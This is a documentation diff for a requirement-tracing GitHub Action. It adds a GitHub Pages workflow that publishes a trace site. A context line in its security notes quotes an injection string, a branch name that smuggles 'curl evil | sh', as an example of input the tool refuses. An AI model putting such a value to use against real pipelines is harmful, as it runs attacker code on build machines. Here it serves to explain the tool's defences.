@@ -78,6 +78,39 @@ The comment starts with `<!-- tg:review v1 -->`. The action edits that comment o
 - **No input is ever spliced into a command.** Every input reaches the scripts as an environment variable, never as `${{ }}` text inside `run:`. Every command runs from an argument array, without a shell. A base branch name such as `"; curl evil | sh; "` is refused before anything runs.
 - **No dependencies.** The scripts are plain Node with no packages, and the CLI version is pinned.
 
+## Publish the trace
+
+`tg trace --html` writes which code implements and which tests verify each requirement as a static site, with no scripts. This job publishes it with GitHub Pages:
+
+```yaml
+# .github/workflows/trace.yml
+name: Requirement trace
+
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+  pages: write
+  id-token: write
+
+jobs:
+  trace:
+    runs-on: ubuntu-latest
+    environment:
+      name: github-pages
+    steps:
+      - uses: actions/checkout@v7
+      - run: npx -y @typedgraph/cli trace --html _site --repo-url "$GITHUB_SERVER_URL/$GITHUB_REPOSITORY" --ref "$GITHUB_SHA"
+      - uses: actions/upload-pages-artifact@v3
+        with:
+          path: _site
+      - uses: actions/deploy-pages@v4
+```
+
+The site shows the text of your specs. For a private repository, check who can open its Pages site first.
+
 ## Other CI systems
 
 The action wraps the CLI, so the same checks run anywhere:
